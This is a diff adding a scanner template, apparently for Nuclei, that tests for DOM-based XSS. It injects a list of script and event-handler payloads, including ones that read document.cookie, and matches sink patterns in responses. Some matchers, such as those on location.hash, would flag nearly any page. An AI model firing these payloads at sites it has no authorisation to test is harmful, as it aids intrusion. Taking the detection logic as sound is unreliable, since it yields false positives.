@@ -1,0 +1,162 @@
+id: dom-based-xss-detection
+
+info:
+  name: DOM-Based XSS Detection
+  author: m0erbye
+  severity: high
+  description: |
+    Detects DOM-based Cross-Site Scripting vulnerabilities by testing common JavaScript sinks
+    that process URL fragments, hash values, and other client-side sources.
+  reference:
+    - https://owasp.org/www-community/attacks/DOM_Based_XSS
+    - https://portswigger.net/web-security/cross-site-scripting/dom-based
+  tags: xss,dom,javascript,client-side
+  metadata:
+    max-request: 30
+
+http:
+  - pre-condition:
+      - type: dsl
+        dsl:
+          - 'method == "GET"'
+
+    payloads:
+      dom_xss:
+        # Hash/Fragment based
+        - '#<img src=x onerror=alert(1)>'
+        - '#<svg onload=alert(1)>'
+        - '#javascript:alert(1)'
+        - '#<script>alert(1)</script>'
+        # URL parameter based
+        - '?param=<img src=x onerror=alert(1)>'
+        - '?callback=alert(1)'
+        - '?jsonp=alert'
+        # document.write sinks
+        - '?message=<script>alert(document.domain)</script>'
+        - '?content="><script>alert(1)</script>'
+        # innerHTML sinks
+        - '?html=<img src=x onerror=alert(1)>'
+        - '?data=<iframe src=javascript:alert(1)>'
+        # eval() sinks
+        - '?code=alert(1)'
+        - '?expr=1);alert(1);void(0'
+        # location sinks
+        - '?redirect=javascript:alert(1)'
+        - '?url=javascript:alert(document.domain)'
+        # setTimeout/setInterval sinks
+        - '?callback=alert(1)'
+        - '?fn=alert(document.cookie)'
+        # jQuery sinks
+        - '?selector=<img src=x onerror=alert(1)>'
+        - '$(\'<img src=x onerror=alert(1)>\')'
+        # AngularJS sinks
+        - '{{constructor.constructor(\'alert(1)\')()}}'
+        - '{{$on.constructor(\'alert(1)\')()}}'
+        # Template literals
+        - '${alert(1)}'
+        - '`${alert(1)}`'
+        # Data attributes
+        - '?data-custom=<img src=x onerror=alert(1)>'
+        # Hash with encoded payload
+        - '#%3Cimg%20src%3Dx%20onerror%3Dalert(1)%3E'
+        - '#%3Csvg%20onload%3Dalert(1)%3E'
+
+    fuzzing:
+      - part: query
+        mode: single
+        type: postfix
+        fuzz:
+          - "{{dom_xss}}"
+
+      - part: query
+        mode: single
+        keys:
+          - q
+          - search
+          - query
+          - callback
+          - jsonp
+          - message
+          - content
+          - html
+          - data
+          - code
+          - expr
+          - redirect
+          - url
+          - fn
+          - selector
+        fuzz:
+          - "{{dom_xss}}"
+
+      - part: path
+        mode: single
+        type: postfix
+        fuzz:
+          - "{{dom_xss}}"
+
+    stop-at-first-match: true
+    
+    matchers-condition: or
+    matchers:
+      - type: word
+        part: body
+        words:
+          # Look for reflected payloads in JavaScript context
+          - 'document.write("<img src=x onerror=alert(1)>")'
+          - 'innerHTML = "<img src=x onerror=alert(1)>"'
+          - 'eval("alert(1)")'
+          - 'setTimeout("alert(1)")'
+          - 'location.href = "javascript:alert(1)"'
+          - '$.html("<img src=x onerror=alert(1)>")'
+          - 'dangerouslySetInnerHTML'
+        condition: or
+        case-insensitive: true
+
+      - type: regex
+        part: body
+        regex:
+          # Detection of dangerous sinks with user input
+          - 'document\.write\([^)]*<[^>]*on\w+\s*='
+          - 'innerHTML\s*=\s*[^;]*<[^>]*on\w+\s*='
+          - 'eval\s*\([^)]*alert'
+          - 'setTimeout\s*\([^)]*alert'
+          - 'setInterval\s*\([^)]*alert'
+          - '\$\([\'"][^)]*<[^>]*on\w+\s*='
+          - 'location\s*=\s*[\'"]javascript:'
+          - 'location\.href\s*=\s*[\'"]javascript:'
+        condition: or
+        case-insensitive: true
+
+      - type: regex
+        part: body
+        regex:
+          # Look for hash/fragment reading
+          - 'location\.hash'
+          - 'window\.location\.hash'
+          - 'document\.URL'
+          - 'document\.documentURI'
+          - 'document\.baseURI'
+          - 'location\.search'
+          - 'location\.href'
+        condition: or
+
+      - type: word
+        part: body
+        words:
+          # Framework-specific sinks
+          - 'ng-bind-html'
+          - 'v-html'
+          - 'dangerouslySetInnerHTML'
+          - '__html:'
+        condition: or
+
+    extractors:
+      - type: regex
+        part: body
+        regex:
+          - '(document\.write\([^)]+\))'
+          - '(innerHTML\s*=\s*[^;]+)'
+          - '(eval\([^)]+\))'
+          - '(location\.href\s*=\s*[^;]+)'
+          - '(\$\([\'"][^\)]+\)\.html\([^)]+\))'
